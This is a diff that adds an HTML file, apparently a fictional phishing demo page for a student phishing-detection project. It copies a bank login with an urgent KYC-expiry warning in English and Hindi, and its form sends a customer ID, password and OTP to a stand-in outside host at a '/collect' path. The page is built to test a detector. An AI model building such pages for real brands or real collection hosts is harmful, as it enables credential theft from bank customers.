@@ -1,0 +1,66 @@
+<!doctype html>
+<!--
+  FICTIONAL DEMO PAGE for the PhishSecure B.Tech project.
+  "Bharat Demo Bank" does not exist. This is an original design, not copied from any
+  real bank. It imitates the TRICKS of a phishing page so PhishSecure's Layer 5 fires:
+    - a password box + the brand name in the title on a site that is not the official one
+    - a login form that POSTs to a different website (a reserved .example name)
+  demo.js stops the form from ever being sent. Served by: python -m tools.demo_site
+-->
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Bharat Demo Bank | Net Banking Login</title>
+    <link rel="stylesheet" href="/style.css" />
+  </head>
+  <body>
+    <div class="demo-strip" role="note">
+      Fictional demo page for PhishSecure. Not a real bank. Do not enter real details.
+      · काल्पनिक डेमो पेज। असली जानकारी न डालें।
+    </div>
+
+    <header class="topbar">
+      <div class="logo" aria-hidden="true">BDB</div>
+      <div>
+        <p class="bank-name">Bharat Demo Bank</p>
+        <p class="tagline">Banking for every village and city</p>
+      </div>
+    </header>
+
+    <main class="layout">
+      <section class="notice" aria-label="Urgent notice">
+        <h1>Your account will be blocked in 24 hours</h1>
+        <p>
+          Your KYC has expired. Log in now and verify your account to avoid suspension of
+          net banking and UPI services.
+        </p>
+        <p class="notice-hi">आपका KYC समाप्त हो गया है। खाता बंद होने से बचाने के लिए अभी लॉगिन करें।</p>
+      </section>
+
+      <section class="card" aria-label="Net banking login">
+        <h2>Net Banking Login</h2>
+        <!-- POSTs to ANOTHER site: that is what Layer 5's second rule looks for. -->
+        <form id="login" method="post" action="https://bdb-secure-verify.example/collect">
+          <label for="customer-id">Customer ID</label>
+          <input id="customer-id" name="customer_id" autocomplete="off" />
+
+          <label for="password">Password</label>
+          <input id="password" name="password" type="password" autocomplete="off" />
+
+          <label for="otp">OTP sent to your mobile</label>
+          <input id="otp" name="otp" inputmode="numeric" autocomplete="off" />
+
+          <button type="submit">Login and verify KYC</button>
+        </form>
+        <p id="demo-message" class="demo-message" role="status" hidden></p>
+      </section>
+    </main>
+
+    <footer class="footer">
+      © Bharat Demo Bank (fictional). Made for a PhishSecure demonstration only.
+    </footer>
+
+    <script src="/demo.js"></script>
+  </body>
+</html>
